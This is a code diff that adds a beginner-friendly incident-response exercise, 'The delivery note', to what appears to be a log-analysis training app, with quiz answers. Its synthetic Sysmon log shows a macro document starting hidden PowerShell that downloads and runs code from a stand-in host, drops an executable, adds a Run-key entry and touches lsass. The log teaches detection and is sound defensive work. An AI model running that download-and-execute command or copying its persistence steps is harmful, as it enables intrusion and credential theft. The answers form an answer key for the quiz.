@@ -727,5 +727,44 @@ export const SCENARIOS = [
     "why": "A key added to a repository doesn't belong to anyone's account, so canceling the token leaves it working."
    }
   ]
+ },
+ {
+  "id": "attachment",
+  "title": "The delivery note",
+  "level": "Intermediate",
+  "system": "Windows",
+  "blurb": "Someone opened a file from an email and nothing seemed to happen. Find out what it did.",
+  "text": "2026-12-22T08:01:10.000Z DESK-09 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\t.vance\" Image=\"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE\" CommandLine=\"OUTLOOK.EXE\" ParentImage=\"C:\\Windows\\explorer.exe\"\n2026-12-22T08:03:42.000Z DESK-11 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE\" CommandLine=\"OUTLOOK.EXE\" ParentImage=\"C:\\Windows\\explorer.exe\"\n2026-12-22T08:05:00.000Z DESK-11 EventID=10 Channel=\"Microsoft-Windows-Sysmon/Operational\" SourceImage=\"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18\\MsMpEng.exe\" TargetImage=\"C:\\Windows\\System32\\lsass.exe\" GrantedAccess=\"0x1010\" SourceUser=\"NT AUTHORITY\\SYSTEM\"\n2026-12-22T08:20:31.000Z DESK-09 EventID=13 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\t.vance\" Image=\"C:\\Users\\t.vance\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" TargetObject=\"HKU\\S-1-5-21-1-1109\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDrive\" Details=\"'C:\\Users\\t.vance\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe' /background\"\n2026-12-22T08:44:12.000Z DESK-09 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\t.vance\" Image=\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.9\" DestinationIp=\"192.0.2.80\" DestinationPort=\"443\"\n2026-12-22T09:10:05.000Z DESK-09 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\t.vance\" Image=\"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE\" CommandLine=\"EXCEL.EXE 'C:\\Users\\t.vance\\Documents\\stock-count.xlsx'\" ParentImage=\"C:\\Windows\\explorer.exe\"\n2026-12-22T09:30:00.000Z DESK-09 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\t.vance\" Image=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" CommandLine=\"powershell.exe -File \\\\files\\it\\map-printers.ps1\" ParentImage=\"C:\\Windows\\explorer.exe\"\n2026-12-22T10:14:02.000Z DESK-11 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" CommandLine=\"WINWORD.EXE /n 'C:\\Users\\r.osei\\Downloads\\delivery-note-4471.docm'\" ParentImage=\"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE\"\n2026-12-22T10:14:19.000Z DESK-11 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" CommandLine=\"powershell.exe -w hidden -c IEX (New-Object Net.WebClient).DownloadString('https://parcel-note.example/t')\" ParentImage=\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\"\n2026-12-22T10:14:21.000Z DESK-11 EventID=22 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" QueryName=\"parcel-note.example\"\n2026-12-22T10:14:22.000Z DESK-11 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.11\" DestinationIp=\"203.0.113.77\" DestinationPort=\"443\"\n2026-12-22T10:15:03.000Z DESK-11 EventID=11 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" TargetFilename=\"C:\\Users\\Public\\printhelp.exe\"\n2026-12-22T10:15:06.000Z DESK-11 EventID=13 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" TargetObject=\"HKU\\S-1-5-21-1-1111\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\PrintHelper\" Details=\"C:\\Users\\Public\\printhelp.exe\"\n2026-12-22T10:15:09.000Z DESK-11 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Users\\Public\\printhelp.exe\" CommandLine=\"C:\\Users\\Public\\printhelp.exe\" ParentImage=\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"\n2026-12-22T10:15:11.000Z DESK-11 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Users\\Public\\printhelp.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.11\" DestinationIp=\"203.0.113.77\" DestinationPort=\"443\"\n2026-12-22T10:20:40.000Z DESK-09 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\t.vance\" Image=\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.9\" DestinationIp=\"192.0.2.81\" DestinationPort=\"443\"\n2026-12-22T10:25:11.000Z DESK-11 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Users\\Public\\printhelp.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.11\" DestinationIp=\"203.0.113.77\" DestinationPort=\"443\"\n2026-12-22T10:35:12.000Z DESK-11 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Users\\Public\\printhelp.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.11\" DestinationIp=\"203.0.113.77\" DestinationPort=\"443\"\n2026-12-22T10:41:27.000Z DESK-11 EventID=10 Channel=\"Microsoft-Windows-Sysmon/Operational\" SourceUser=\"EXAMPLE\\r.osei\" SourceImage=\"C:\\Users\\Public\\printhelp.exe\" TargetImage=\"C:\\Windows\\System32\\lsass.exe\" GrantedAccess=\"0x1010\"\n2026-12-22T10:45:11.000Z DESK-11 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Users\\Public\\printhelp.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.11\" DestinationIp=\"203.0.113.77\" DestinationPort=\"443\"\n2026-12-22T10:55:12.000Z DESK-11 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Users\\Public\\printhelp.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.11\" DestinationIp=\"203.0.113.77\" DestinationPort=\"443\"\n2026-12-22T11:05:11.000Z DESK-11 EventID=3 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Users\\Public\\printhelp.exe\" Initiated=\"true\" Protocol=\"tcp\" SourceIp=\"10.0.8.11\" DestinationIp=\"203.0.113.77\" DestinationPort=\"443\"\n2026-12-22T11:10:00.000Z DESK-11 EventID=1 Channel=\"Microsoft-Windows-Sysmon/Operational\" User=\"EXAMPLE\\r.osei\" Image=\"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE\" CommandLine=\"EXCEL.EXE 'C:\\Users\\r.osei\\Documents\\invoices.xlsx'\" ParentImage=\"C:\\Windows\\explorer.exe\"",
+  "questions": [
+   {
+    "q": "Which file did they open?",
+    "a": "delivery-note-4471.docm",
+    "also": [
+     "delivery-note-4471"
+    ],
+    "why": "The m in .docm means it can carry macros, small programs that run inside Word."
+   },
+   {
+    "q": "Which program did Word start?",
+    "a": "powershell",
+    "also": [
+     "powershell.exe"
+    ],
+    "why": "Word has no everyday reason to do that."
+   },
+   {
+    "q": "What name does the program use to open again at sign-in?",
+    "a": "PrintHelper",
+    "why": "The name sounds normal, but its file is in a public folder."
+   },
+   {
+    "q": "Which program holding passwords did it look inside?",
+    "a": "lsass.exe",
+    "also": [
+     "lsass"
+    ],
+    "why": "Antivirus does that too, so check which program was looking."
+   }
+  ]
  }
 ];
